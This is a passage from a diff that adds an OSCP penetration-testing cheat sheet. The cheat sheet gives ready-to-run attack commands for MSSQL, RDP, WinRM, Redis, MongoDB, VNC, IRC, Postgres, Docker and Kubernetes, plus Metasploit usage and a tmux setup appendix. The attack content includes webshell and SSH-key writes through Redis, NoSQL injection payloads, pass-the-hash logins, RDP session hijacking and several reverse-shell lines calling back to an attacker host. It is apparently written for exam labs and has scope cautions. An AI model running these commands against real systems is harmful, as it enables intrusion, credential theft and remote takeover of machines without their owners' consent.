+EXEC sp_configure 'Ole Automation Procedures', 1; RECONFIGURE;
+DECLARE @shell INT;
+EXEC sp_OACreate 'WScript.Shell', @shell OUTPUT;
+EXEC sp_OAMethod @shell, 'Run', NULL, 'cmd /c whoami &gt; C:\output.txt', 0, TRUE;
+
+# ── LINKED SERVER ATTACK ──
+EXEC ('SELECT @@version') AT [&lt;srvname-from-sysservers&gt;];   # replace with a real srvname from the sysservers query above — [linkedserver] is not a name
+EXEC ('EXEC xp_cmdshell ''whoami''') AT [&lt;srvname-from-sysservers&gt;];
+
+# ── FILE READ ──
+CREATE TABLE t (content NVARCHAR(4000));
+BULK INSERT t FROM 'c:\windows\win.ini' WITH (ROWTERMINATOR = '\n');
+SELECT * FROM t;
+
+# Forced-authentication / poisoning workflow intentionally omitted.
+
+# ── NMAP + CME ──
+nmap --script ms-sql-info,ms-sql-config,ms-sql-empty-password -p1433 $IP
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" -d "$DOMAIN" -q "SELECT @@version"
+nxc mssql $IP -u "$AUTH_USER" -p "$AUTH_PASS" --local-auth -q "EXEC xp_cmdshell 'whoami'"
+</code></pre>
+</details>
+<details id="ref-4-13-rdp-port-3389">
+<summary>🖥️ 4.13 RDP --- Port 3389</summary>
+<p><code>[PORT:3389] [SERVICE:RDP]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap --script rdp-enum-encryption,rdp-vuln-ms12-020 $IP -p3389
+nmap --script rdp-enum-encryption -p3389 $IP
+
+# ── CONNECT ──
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP +clipboard              # Enable clipboard
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP /drive:kali,/tmp        # Mount /tmp as share
+xfreerdp /u:"$AUTH_USER" /d:"$DOMAIN" /v:$IP /dynamic-resolution /cert-ignore
+xfreerdp /u:Administrator /pth:NTLMHASH /v:$IP          # Pass-the-hash!
+rdesktop -u "$AUTH_USER" $IP -g 1280x720   # legacy fallback only — try xfreerdp first
+rdesktop -u "$AUTH_USER" $IP -r disk:share=/tmp         # Mount share
+
+# ── PASS-THE-HASH RDP ──
+# Requires: Restricted Admin Mode enabled on target
+# STATE CHANGE: first record the current value and write the rollback command.
+reg query "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin
+# Enable only if the proven path requires it and you have local admin:
+reg add "HKLM\System\CurrentControlSet\Control\Lsa" /v DisableRestrictedAdmin /t REG_DWORD /d 0 /f
+xfreerdp /u:Administrator /pth:NTLMHASH /v:$IP
+
+# ── CVEs ──
+# BlueKeep (CVE-2019-0708) - Pre-auth RCE - Windows 7/2008R2/2003/XP
+# PATCH CHECK FIRST: confirm the target is actually unpatched (build / installed updates
+# against MSRC CVE-2019-0708) before touching the exploit — a patched host wastes the
+# one-target MSF lock and the attempt. nmap check alone does not prove exploitability.
+# Correct BlueKeep check: compare the target build / installed updates against the
+# MSRC CVE-2019-0708 fixed builds (nmap rdp-vuln-ms12-020 checks MS12-020/CVE-2012-0002,
+# a DIFFERENT vulnerability — it says nothing about BlueKeep patch status).
+#   nmap -sV -p3389 $IP   # record the exact build, then check it against the MSRC fixed-build list
+# WARNING — UNSTABLE: BlueKeep can BSOD / crash the target. Do NOT run it without a
+# snapshot (lab) or a second shell / second path already banked, and only after the
+# patch check above. A crashed target can cost the machine.
+# MSF ONE-TARGET LOCK — only after choosing this target: use exploit/windows/rdp/cve_2019_0708_bluekeep_rce
+# DejaBlue (CVE-2019-1181/1182) - Windows 7 SP1/2008R2/2012/2012R2/8.1/10; published 13 Aug 2019; CVSS 9.8 both; fixed Aug 2019 rollups. Same RDP RCE family as BlueKeep — same patch-check + BSOD rules apply.
+
+# ── ONLINE GUESSING — LAST RESORT ──
+# Confirm scope + lockout policy; use only a small, evidence-derived shortlist.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -l administrator -P "$SHORTLIST" rdp://$IP -t 1 -f
+test -s "$SHORTLIST" &amp;&amp; crowbar -b rdp -s $IP/32 -u user -C "$SHORTLIST" -n 1
+
+# ── SCREENSHOTTING (if RDP session alive but locked) ──
+# If you have code exec but no interactive:
+# List sessions FIRST — session 1 is frequently the wrong session (or does not exist):
+query user
+qwinsta
+tscon &lt;ID&gt; /dest:console   # Hijack another user's session — use the real ID from above, not a hardcoded 1!
+</code></pre>
+</details>
+<details id="ref-4-14-winrm-ports-5985-5986">
+<summary>🔧 4.14 WinRM --- Ports 5985, 5986</summary>
+<p><code>[PORT:5985] [PORT:5986] [SERVICE:WINRM]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CHECK IF ACCESSIBLE ──
+nmap -p5985,5986 $IP
+nxc winrm $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+
+# ── EVIL-WINRM (best tool) ──
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS"
+evil-winrm -i $IP -u user -H NTLMHASH          # PtH
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" -S            # SSL (port 5986)
+# -e uploads/execs binaries, -s loads PS1 scripts — each flag on its own line, no trailing comment after a backslash:
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" \
+  -e /path/to/executables \
+  -s /path/to/ps1-scripts
+
+# Inside evil-winrm:
+# upload /local/file C:\remote\file
+# download C:\remote\file /local/file
+# Invoke-Binary /path/to/binary   (bypass AV)
+# menu    → shows available commands
+
+# ── SSL WINRM (5986) ──
+evil-winrm -i $IP -u "$AUTH_USER" -p "$AUTH_PASS" -S   # -S defaults to 5986 — do not add -P 5986
+# Or with cert:
+evil-winrm -i $IP -c cert.pem -k key.pem -S
+</code></pre>
+</details>
+<details id="ref-4-15-redis-port-6379">
+<summary>! 4.15 Redis --- Port 6379</summary>
+<p><code>[PORT:6379] [SERVICE:REDIS]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── UNAUTHENTICATED ACCESS ──
+# Reference PoC (redis-rce, not a command): https://github.com/Ridter/redis-rce/pull/5
+redis-cli -h $IP ping          # PONG = accessible
+redis-cli -h $IP
+&gt; info server                   # Version + OS
+&gt; config get *                  # All config settings — needs auth; if ping returns NOAUTH, run the AUTH block first
+&gt; SCAN 0                        # List keys — never KEYS * (blocks a large DB)
+&gt; get key_name                  # Get key value
+&gt; dbsize                        # Count of keys
+
+# ── WITH AUTH ──
+# Do NOT use -a (deprecated in Redis 6+, warns on every call, and leaks the password in ps/history):
+# Connect, then AUTH inside the shell (see next lines).
+redis-cli -h $IP
+&gt; AUTH password
+
+# ── WEBSHELL VIA REDIS ──
+redis-cli -h $IP
+&gt; config set dir /var/www/html
+&gt; config set dbfilename shell.php
+&gt; set pwn "&lt;?php system($_GET['cmd']); ?&gt;"
+&gt; save
+# → Access: http://$IP/shell.php?cmd=id
+
+# ── SSH KEY VIA REDIS ──
+ssh-keygen -t rsa -f /tmp/redis_key -N ""
+(echo -e "\n\n"; cat /tmp/redis_key.pub; echo -e "\n\n") &gt; /tmp/spaced.txt
+# MUTATION GATE: record CONFIG GET dir/dbfilename and preserve the destination first.
+redis-cli -h $IP config get dir
+redis-cli -h $IP config get dbfilename
+redis-cli -h $IP -x set pwn &lt; /tmp/spaced.txt
+redis-cli -h $IP config set dir /root/.ssh/
+redis-cli -h $IP config set dbfilename authorized_keys
+redis-cli -h $IP save
+ssh -i /tmp/redis_key root@$IP
+
+# ── REDIS CRON JOB RCE — DESTRUCTIVE LAST RESORT ──
+# This can overwrite a privileged crontab. Back it up and write rollback first.
+# BACKUP FIRST (the section's own warning, made actionable): record the current config and
+# copy any existing crontab before overwriting it — rollback is: config set dir/dbfilename
+# back to the recorded values, restore the copied file, then save.
+redis-cli -h $IP config get dir
+redis-cli -h $IP config get dbfilename
+# cp /var/spool/cron/crontabs/root /tmp/root.cron.bak   # on the target, if the file exists
+redis-cli -h $IP config set dir /var/spool/cron/crontabs/
+redis-cli -h $IP config set dbfilename root
+redis-cli -h $IP set pwn "\n\n* * * * * bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1\n\n"
+redis-cli -h $IP save
+
+# ── ONLINE GUESSING — LAST RESORT ──
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -P "$SHORTLIST" redis://$IP -t 1 -f
+</code></pre>
+</details>
+<details id="ref-4-16-oracle-tns-port-1521">
+<summary>🔶 4.16 Oracle TNS --- Port 1521</summary>
+<p><code>[PORT:1521] [SERVICE:ORACLE]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── LISTENER / VERSION FIRST ──
+nmap --script oracle-tns-version -p1521 $IP
+tnscmd10g version -h $IP
+tnscmd10g status -h $IP
+
+# ── SERVICE NAME / SID ──
+# Prefer names learned from app config, errors, files or listener output.
+# If still unknown, use ONE focused discovery method and stop when you have a candidate:
+odat sidguesser -s $IP -p 1521
+
+# ── AUTH — KEEP PASSWORD OUT OF THE COMMAND LINE ──
+# SQL*Plus prompts for the password. Replace SID/SERVICE only after discovery.
+# sqlplus (Oracle Instant Client) is NOT shipped with Kali and is not in the Kali repos —
+# install it pre-exam from Oracle's site. Without it, use the odat-only path (odat sidguesser / modules above).
+sqlplus -L user@//$IP:1521/&lt;SID-from-sidguesser&gt;   # SID from the odat sidguesser step above — a literal SID fails with ORA-12505
+
+# ── AFTER AUTH ──
+# Record user/roles/version, then choose ONE exact ODAT/SQL path supported by evidence.
+# Do NOT run `odat all` by default. Do NOT start broad password guessing.
+# Check the installed syntax before an exact module:
+odat --help
+
+# Decision path:
+# listener/version → SID/service → justified credential → DB role/privileges
+# → exact prerequisite-backed module only if it advances the target
+</code></pre>
+</details>
+<details id="ref-4-17-mongodb-port-27017">
+<summary>🍃 4.17 MongoDB --- Port 27017</summary>
+<p><code>[PORT:27017] [SERVICE:MONGODB]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── CONNECT ──
+# The legacy `mongo` shell was removed in MongoDB 6.0 and is not on current Kali — use mongosh:
+mongosh "mongodb://$IP:27017/admin" -u "$AUTH_USER" -p   # password prompt
+mongosh "mongodb://$IP:27017/" 
+
+# ── ENUMERATION ──
+&gt; show dbs
+&gt; use admin
+&gt; db.getUsers()
+&gt; db.runCommand({connectionStatus:1})
+&gt; db.adminCommand({listDatabases:1})
+&gt; show collections
+&gt; db.&lt;collection-from-show-collections&gt;.find().pretty()   # replace "collection" with a real name from show collections above
+
+# ── NOSQL INJECTION ──
+# In web forms that use MongoDB backend:
+username[$ne]=invalid&amp;password[$ne]=invalid   # Not-equal bypass
+username=admin&amp;password[$regex]=.*            # Regex bypass
+{"username": {"$gt": ""}, "password": {"$gt": ""}}
+# Mongo Injection payloads:
+username=admin'%20||%20'1'=='1'&amp;password=x
+</code></pre>
+</details>
+<details id="ref-4-18-vnc-ports-5900-5909">
+<summary>🖥️ 4.18 VNC --- Ports 5900-5909</summary>
+<p><code>[PORT:5900] [SERVICE:VNC]</code></p>
+<pre class="ref-code"><code class="language-bash"># ── FINGERPRINT ──
+nmap -sV -p5900 $IP
+nmap -Pn -n --script vnc-info -p5900 $IP
+
+# ── CONNECT ──
+vncviewer $IP
+vncviewer $IP:1           # Display 1
+vncviewer $IP::5901       # Explicit port
+
+# ── ONLINE GUESSING — LAST RESORT ──
+# Confirm scope + lockout policy; use only a small, evidence-derived shortlist.
+SHORTLIST=notes/password-shortlist.txt
+test -s "$SHORTLIST" &amp;&amp; hydra -P "$SHORTLIST" $IP vnc -t 1
+test -s "$SHORTLIST" &amp;&amp; medusa -h $IP -P "$SHORTLIST" -M vnc -t 1
+
+# ── DECRYPT SAVED VNC PASSWORD ──
+# Found .vnc config or registry entry
+# Decrypt (uses fixed 3DES key):
+python3 -c "
+import base64; from Crypto.Cipher import DES3
+enc = bytes.fromhex('HEXPASSWORD')   # VNC password = 8 bytes = 16 hex chars — if your hex is longer, take the first 16 chars
+key = b'\xe8\x4a\xd6\x60\xc4\x72\x1a\xe0'
+print(DES3.new(key, DES3.MODE_ECB).decrypt(enc).rstrip(b'\x00'))"
+# Or use: vncpwd / vncpasswd tool
+</code></pre>
+</details>
+<details id="ref-4-19-other-notable-services">
+<summary>📞 4.19 Other Notable Services</summary>
+<p><code>[SERVICE:UNKNOWN] [SERVICE:4.19]</code> — unknown service: banner → TLS cert → manual protocol identification (see C1).</p>
+<pre class="ref-code"><code class="language-bash"># ── TELNET (23) ──
+telnet $IP 23
+# Test only a justified default/known credential manually; do not spray by default.
+nmap -Pn -n -sV --script telnet-encryption -p23 $IP
+
+# ── POP3 (110) ──
+nc -nv $IP 110
+USER admin
+PASS &lt;password&gt;   # replace with the discovered/default password ($AUTH_PASS) — the literal word "password" is not a password
+LIST           # List emails
+RETR 1         # Read email 1
+
+# ── IMAP (143) ──
+nc -nv $IP 143
+a LOGIN &lt;user&gt; &lt;password&gt;   # replace both — $AUTH_USER / $AUTH_PASS
+a LIST "" "*"
+a SELECT INBOX
+a FETCH 1 BODY[]
+
+# ── IRC (6667) ──
+nmap --script irc-botnet-channels,irc-info -p6667 $IP
+# UnrealIRCd backdoor (CVE-2010-2075) — UnrealIRCd 3.2.8.1 only (backdoored release); disclosed 12 Jun 2010, CVSS 7.5; check the version in the 6667 banner first
+nc -nv $IP 6667
+AB; bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1
+
+# ── RSYNC (873) ──
+rsync rsync://$IP/                    # List modules
+rsync rsync://$IP/share               # List share contents
+# ONLY when one exact artifact is necessary to compromise the target:
+# rsync rsync://$IP/share/path/NECESSARY_FILE loot/necessary/
+echo 'test' &gt; /tmp/rsync-test.txt   # create the local file first
+rsync /tmp/rsync-test.txt "rsync://$IP/&lt;module-from-list-above&gt;/"  # real module name from rsync rsync://$IP/ — "share" is a placeholder; upload only after proving the module is writable
+# Do not recursively mirror a module to Kali; delete any necessary local copy after the objective.
+
+# ── CUPS (631) ──
+curl http://$IP:631/
+nmap --script cups-info -p631 $IP
+
+# ── DOCKER API (2375, 2376) ──
+curl http://$IP:2375/version
+curl http://$IP:2375/containers/json
+docker -H tcp://$IP:2375 ps
+docker -H tcp://$IP:2375 run -v /:/mnt -it alpine chroot /mnt sh
+curl -k https://$IP:2376/version   # TLS API — plain HTTP returns nothing on 2376
+docker -H tcp://$IP:2376 --tlsverify ps   # needs client certs; without them the curl above is the check
+
+# ── KUBERNETES API (6443, 8443, 8080) ──
+curl https://$IP:6443/api/v1 -k
+kubectl --server=https://$IP:6443 --insecure-skip-tls-verify=true get pods --all-namespaces   # skip-TLS-verify is a lab/exam probe only, not a production habit
+# kubectl is NOT on stock Kali — curl fallback (no install needed): curl -k https://$IP:6443/api/v1/namespaces/default/pods
+
+# ── ELASTICSEARCH (9200) ──
+curl http://$IP:9200/
+curl http://$IP:9200/_cat/indices
+curl http://$IP:9200/&lt;index-from-_cat_indices&gt;/_search?pretty   # "index" is not a real index — use one from the _cat/indices line above
+
+# ── CASSANDRA (9042) ──
+nmap --script cassandra-info -p9042 $IP
+
+# ── POSTGRES (5432) ──
+# psql prompts for a password (use -W to force the prompt):
+psql -h $IP -U postgres
+psql -h $IP -U postgres -c "\l"      # List databases
+psql -h $IP -U postgres -c "SELECT pg_read_file('/etc/passwd')"
+# COPY TO PROGRAM needs a SUPERUSER login — check first (psql prompts for a password; -W forces the prompt):
+psql -h $IP -U postgres -W -c "SELECT usesuper FROM pg_user WHERE usename = current_user;"
+# Run the COPY lines below ONLY if usesuper is true.
+psql -h $IP -U postgres -c "COPY (SELECT '') TO PROGRAM 'id'"
+# RCE via COPY TO PROGRAM:
+psql -h $IP -U postgres -c "COPY (SELECT '') TO PROGRAM 'bash -c ''bash -i &gt;&amp; /dev/tcp/$LHOST/$LPORT 0&gt;&amp;1'''"
+
+# ── KERBEROS (88) ──
+# See Active Directory section for full Kerb attacks
+nmap --script krb5-enum-users --script-args krb5-enum-users.realm=domain.com -p88 $IP
+# Prefer a small evidence-derived list; avoid mega-list enumeration by default.
+kerbrute userenum -d domain.com users.txt --dc $IP -o valid_users.txt
+</code></pre>
+</details>
+<hr/>
+<h2 id="ref-5-vulnerability-identification">5. VULNERABILITY IDENTIFICATION</h2>
+<details id="ref-5-1-searchsploit-master-workflow">
+<summary>🔎 5.1 Searchsploit --- Master Workflow</summary>
+<pre class="ref-code"><code class="language-bash"># ── BASIC SEARCH ──
+searchsploit apache 2.4.49
+searchsploit openssh 7.2
+searchsploit "windows 7" "privilege escalation"
+searchsploit -t "Remote" "Buffer Overflow"    # Title search
+
+# ── FLAGS ──
+searchsploit -x 12345          # Examine (read without copying)
+searchsploit -m 12345          # Mirror (copy to current dir)
+searchsploit -w 12345          # Show web URL
+searchsploit --update          # Update database
+searchsploit -p 12345          # Full path
+
+# ── SEARCH FROM NMAP OUTPUT ──
+test -f scans/nmap/tcp-detail.xml &amp;&amp; searchsploit --nmap scans/nmap/tcp-detail.xml || echo "run §3.1 STEP 2 first"
+
+# ── FIX EXPLOITS (common issues) ──
+# Change LHOST/LPORT/RHOST in exploit:
+sed -i "s/LHOST/${LHOST}/g" exploit.py
+# Python2 → Python3:
+# 2to3 is removed on current Kali (Python 3.13) — try: python3 -m lib2to3 exploit.py -w   # else hand-fix print()/urllib imports
+# Check imports, fix urllib issues:
+# urllib.request, urllib.parse instead of urllib in Py3
+
+# ── COMPILE C EXPLOITS ──
+gcc exploit.c -o exploit
+gcc exploit.c -o exploit -m32                          # 32-bit
+gcc exploit.c -o exploit -pthread -lcrypt              # With libs
+gcc exploit.c -o exploit -lpthread                     # Pthread
+# Cross-compile for Windows:
+i686-w64-mingw32-gcc exploit.c -o exploit.exe          # 32-bit Windows
+x86_64-w64-mingw32-gcc exploit.c -o exploit64.exe      # 64-bit Windows
+i686-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32 # With winsock
+
+# ── EXPLOIT MODIFICATION CHECKLIST ──
+# Before running ANY exploit:
+# 1. Read the code — understand what it does
+# 2. Check: does it need a listener? what port?
+# 3. Update IP, port, path variables
+# 4. Check Python version requirements
+# 5. Check library dependencies (pip install X)
+# 6. Test on local machine if possible
+# 7. Note any destructive operations (rm, format, crash)
+</code></pre>
+</details>
+<details id="ref-5-2-metasploit-smart-usage-for-oscp">
+<summary>🎯 5.2 Metasploit --- Smart Usage for OSCP</summary>
+<blockquote>
+<p>⚠️ <strong>EXAM-RESTRICTED</strong> · <code>[REQ:ONE_SELECTED_TARGET]</code> · <code>check</code> commits the selected target · never use Metasploit for pivoting.</p>
+</blockquote>
+<pre class="ref-code"><code class="language-bash"># ── SETUP ──
+msfconsole -q                          # Quiet start
+msf&gt; workspace -a $IP
+msf&gt; db_import scans/nmap/tcp-detail.xml  # Import saved Nmap XML after choosing the MSF target (§3.1 STEP 2 produces tcp-detail.xml)
+
+# ── SEARCH ──
+msf&gt; search type:exploit platform:windows ms17-010
+msf&gt; search cve:2021-41773
+msf&gt; search name:eternalblue
+
+# ── USE WITHOUT METERPRETER (for OSCP — use shell payloads!) ──
+msf&gt; use exploit/windows/smb/ms17_010_eternalblue
+msf&gt; set PAYLOAD windows/shell_reverse_tcp   # NOT meterpreter
+msf&gt; set RHOSTS $IP
+msf&gt; set LHOST $LHOST
+msf&gt; set LPORT $LPORT
+msf&gt; run
+
+# ── AUXILIARY MODULES — THESE *DO* COUNT TOWARD THE ONE-TARGET LIMIT ──
+msf&gt; use auxiliary/scanner/smb/smb_ms17_010   # Just scanning
+msf&gt; use auxiliary/scanner/ssh/ssh_enumusers
+msf&gt; use auxiliary/scanner/mssql/mssql_login
+
+# troubleshooting
+# if msf says "ambiguous" (module name matches several): use the full path, e.g. use exploit/windows/smb/ms17_010_eternalblue — reload with: msf&gt; reload_all   # (not _reload_all_)
+# if after executing _run_ command you are getting unable to load package, then try _msfdb reinit_ in root shell
+
+# ── TIPS ──
+# PAYLOAD QUICK RULE: msfvenom -p chooses a PAYLOAD (not automatically Meterpreter). Prefer windows/shell_reverse_tcp for normal Windows command shells.
+# windows/shell_reverse_tcp = PREFERRED normal stageless Windows command shell; use by default.
+# windows/x64/meterpreter/reverse_tcp = staged Meterpreter, ONLY ONE selected target.
+# Match the exact handler PAYLOAD to msfvenom -p and match LHOST/LPORT.
+# run -j backgrounds the handler; ExitOnSession false keeps the LISTENER alive, not the session.
+# See "msfvenom -p, normal shell vs Meterpreter" in the exam rules reference above.
+# OSCP RULE: Auxiliary/Exploit/Post modules and Meterpreter are limited to ONE target.
+# Even using a module's `check` on a target locks Metasploit usage to that target.
+# Metasploit cannot be used for pivoting.
+# msfvenom and exploit/multi/handler may be used against all targets;
+# Meterpreter payload use is still restricted to the one selected target.
+# Use Nmap/manual tools for scanning other targets and record which target is MSF-locked.
+</code></pre>
+</details>
+<hr/>
+<details id="ref-5-x-2026-cve-triage-methodology-do-not-exploit-by-version-alone">
+<summary>➜ 5.x 2026 CVE Triage Methodology --- Do Not Exploit by Version Alone</summary>
+<pre class="ref-code"><code class="language-text">EXACT PRODUCT
+      ↓
+EXACT VERSION / BUILD / PACKAGE REVISION
+      ↓
+VENDOR ADVISORY
+      ↓
+NVD / SECURITY TRACKER
+      ↓
+LOCAL OR REMOTE?
+      ↓
+AUTHENTICATION / PRIVILEGE REQUIRED?
+      ↓
+CONFIGURATION / MODULE / DRIVER PREREQUISITES
+      ↓
+MITIGATIONS / PATCH BACKPORTS
+      ↓
+PUBLIC PoC / REPRODUCER
+      ↓
+SOURCE + PREREQUISITE REVIEW
+      ↓
+TARGET
+</code></pre>
+<p>Canonical LOCAL/REMOTE gate: the <strong>CVE Context Card in 03 §5.1</strong> is the one canonical card — fill it before giving a version-based exploit serious time. This section is the triage workflow; the card is the per-CVE record.</p>
+<p>For every candidate CVE record:</p>
+<ul>
+<li>[ ] CVE ID</li>
+<li>[ ] Product/component</li>
+<li>[ ] Affected versions/builds</li>
+<li>[ ] Local/remote/authenticated</li>
+<li>[ ] Required privileges</li>
+<li>[ ] Required configuration/module/service</li>
+<li>[ ] Architecture</li>
+<li>[ ] Mitigations</li>
+<li>[ ] Public PoC/reproducer</li>
+<li>[ ] Reliability</li>
+<li>[ ] Detection/validation command</li>
+<li>[ ] Primary reference</li>
+</ul>
+<p><strong>Important:</strong> distro vendors frequently backport security fixes without
+changing the upstream-looking version string. Always check the distro
+package revision/security tracker before declaring a target vulnerable.</p>
+<p>Primary references:</p>
+<ul>
+<li>NVD: <a data-pre-exam-only href="https://nvd.nist.gov/" target="_blank" rel="noopener noreferrer">https://nvd.nist.gov/ ↗</a></li>
+<li>Microsoft MSRC: <a data-pre-exam-only href="https://msrc.microsoft.com/" target="_blank" rel="noopener noreferrer">https://msrc.microsoft.com/ ↗</a></li>
+<li>Ubuntu Security: <a data-pre-exam-only href="https://ubuntu.com/security/notices" target="_blank" rel="noopener noreferrer">https://ubuntu.com/security/notices ↗</a></li>
+<li>Debian Security Tracker: <a data-pre-exam-only href="https://security-tracker.debian.org/" target="_blank" rel="noopener noreferrer">https://security-tracker.debian.org/ ↗</a></li>
+<li>Exploit-DB: <a data-pre-exam-only href="https://www.exploit-db.com/" target="_blank" rel="noopener noreferrer">https://www.exploit-db.com/ ↗</a></li>
+</ul>
+</details>
+<hr/>
+
+<hr/>
+<h2 id="ref-appendix-a-tmux">APPENDIX A — tmux setup &amp; operator runbook (pre-exam / reference)</h2>
+<blockquote><p><strong>Moved here by the 29 Nov 2026 content fix (roast #135/#214):</strong> this appendix holds the full tmux configuration, clipboard setup and during-exam operator runbook that used to sit at the top of this file (sections 1.3 and “During exam”). It is pre-exam setup and reference material — install and test it before exam day, then start this file at host discovery (section 2). Nothing in it was deleted; the anchor IDs are unchanged, so older links to <code>#ref-1-3-tmux-setup-never-work-without-it</code> and <code>#ref-exam-tmux-operator-runbook</code> still work.</p></blockquote>
+<details id="ref-1-3-tmux-setup-never-work-without-it">
+<summary>🖥️ 1.3 tmux Setup — Night Ops theme, working desktop clipboard, automatic evidence logging</summary>
+<p><strong>One installer, one clipboard implementation, one readable theme.</strong> The previous manual configuration had conflicting clipboard plugins and no active theme. This updated setup installs all scripts, backs up any existing ~/.tmux.conf and ~/.tmux-theme.conf, preserves active sessions, and refreshes the tmux display environment. A working provider is confirmed by copying a test string, reading it back and restoring your clipboard. Install and test on the graphical Kali desktop <strong>before exam day</strong>.</p>
+<h3>One-time installation (Kali)</h3>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">git clone https://github.com/anupamjaiswall/OSCP-web-app.git
+cd OSCP-web-app
+bash tmux/install.sh
+bash tmux/install.sh --check
+# If dependencies are already installed: bash tmux/install.sh --no-apt
+# If Git access is restricted: bash tmux/install.sh --no-plugins
+# Reload anytime: tmux source-file ~/.tmux.conf
+# Actual roundtrip test, with previous clipboard restored:
+~/bin/clipboard.sh check
+# Emergency X11 fallback from the tmux buffer:
+tmux save-buffer - | xclip -selection clipboard</code></pre>
+<p><b>What is installed:</b> ~/.tmux.conf, ~/.tmux-theme.conf, and ~/bin/clipboard.sh, tmux-mouse.conf, tmux-splits.conf, tmux-log.sh, tmux-start-log.sh, clean-logs.sh, target.sh, fix-tmux-prefix.sh. The installer keeps timestamped backups. It can update a running tmux server without killing sessions.</p>
+<h3>Visual design — OSCP Night Ops</h3>
+<p>Deep charcoal status bar, warm amber OSCP/session label, teal highlighted active window and active pane borders, visible <b>PREFIX</b> indicator, readable pane command labels, clock and host. Uses tmux 256-colour styles and ordinary fonts (no Nerd Fonts or Powerline required). Source theme LAST, after plugins.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP Night Ops — high-contrast amber + tactical teal, no special font required.
+set -g status on
+set -g status-position bottom
+set -g status-interval 5
+set -g status-justify left
+set -g status-style 'bg=colour234,fg=colour252'
+set -g status-left-length 55
+set -g status-right-length 90
+
+set -g status-left '#[bg=colour172,fg=colour234,bold] OSCP #[bg=colour236,fg=colour252,bold] #{session_name} #[default] '
+set -g window-status-separator ' '
+set -g window-status-format '#[bg=colour236,fg=colour245] #I:#W#{?window_flags,#{window_flags},} #[default]'
+set -g window-status-current-format '#[bg=colour37,fg=colour232,bold] #I:#W#{?window_flags,#{window_flags},} #[default]'
+set -g window-status-activity-style 'fg=colour214,bg=colour236,bold'
+set -g window-status-bell-style 'fg=colour196,bg=colour236,bold'
+set -g status-right '#{?client_prefix,#[bg=colour214,fg=colour232,bold] PREFIX #[default] ,}#[fg=colour109]#{host_short} #[fg=colour245]| #[fg=colour180]%a %d %b #[fg=colour250,bold]%H:%M '
+
+set -g pane-border-style 'fg=colour239'
+set -g pane-active-border-style 'fg=colour37'
+set -g pane-border-status top
+set -g pane-border-format '#[fg=colour109] #{pane_index} #[fg=colour243]#{pane_current_command} '
+set -g message-style 'bg=colour24,fg=colour255,bold'
+set -g message-command-style 'bg=colour236,fg=colour229'
+set -g mode-style 'bg=colour172,fg=colour232,bold'
+set -g clock-mode-colour colour172
+set -g display-panes-colour colour172
+set -g display-panes-active-colour colour37
+set -g display-time 2500</code></pre>
+<h3>Copy and paste — Kali GUI, SSH and Termux</h3>
+<p><kbd>Ctrl+A</kbd> then <kbd>[</kbd>, press <kbd>v</kbd>, select and press lowercase <kbd>y</kbd> (or uppercase <kbd>Y</kbd>): copies into BOTH the internal tmux buffer and your Kali graphical clipboard. Paste into GUI apps with <kbd>Ctrl+V</kbd> (or terminal <kbd>Ctrl+Shift+V</kbd>); <kbd>Ctrl+A</kbd> then <kbd>]</kbd> pastes from the tmux buffer. Mouse drag and release copies too. Middle click pastes the tmux buffer, except where interactive apps capture the event; <kbd>Shift+drag</kbd> may use terminal-native selection.</p>
+<p>The installer now verifies a real clipboard roundtrip and restores the previous clipboard. For Kali GUI, the helper prefers Wayland then X11; Android Termux can use Termux:API when installed. tmux also enables OSC52 for supported SSH/host terminals. These are separate routes to the same clipboard text. A VM may still require bidirectional guest clipboard integration, and some terminals block OSC52 for security.</p>
+
+<h4>Clipboard troubleshooting — when normal copy works but tmux selection does not</h4>
+<p><strong>Outcome: unresolved — use <code>y</code> + <code>Ctrl+A ]</code> as the workaround.</strong> <strong>Observed diagnostic case (Kali X11 / Windows host):</strong> <code>~/bin/clipboard.sh check</code> passed, and running the helper directly inside a tmux pane returned exit code 0; <code>xclip -selection clipboard -o</code> then printed the test string. This confirms the helper and desktop clipboard work from a pane, but does <em>not</em> prove that tmux copy-mode is invoking the helper correctly. A temporary runtime <code>y</code> binding using <code>bash "$HOME/bin/clipboard.sh" copy</code> did not resolve the issue. Do not treat that temporary binding as a permanent fix, and do not rerun the installer just for this symptom.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Run inside the affected tmux pane; direct bridge test
+printf 'TMUX-DIRECT-TEST-123' | "$HOME/bin/clipboard.sh" copy
+echo "Bridge exit code: $?"
+xclip -selection clipboard -o
+echo
+
+# Inspect the server environment and the actual vi copy-mode table
+tmux show-environment -g DISPLAY 2>&1   # an error here means "not set in the server environment" — that IS the finding; start a new server from a desktop terminal
+tmux show-environment -g XAUTHORITY 2>&1
+tmux list-keys -T copy-mode-vi
+</code></pre>
+<p>If the direct test prints <code>TMUX-DIRECT-TEST-123</code>, continue by separating buffer capture from desktop clipboard transfer:</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># First inspect the current internal buffer (it may be old or empty)
+tmux show-buffer
+
+# Enter copy-mode with Ctrl+A then [, select text using Space and movement,
+# then press y. Back at the prompt, inspect both destinations:
+tmux show-buffer
+xclip -selection clipboard -o
+echo</code></pre>
+<ul>
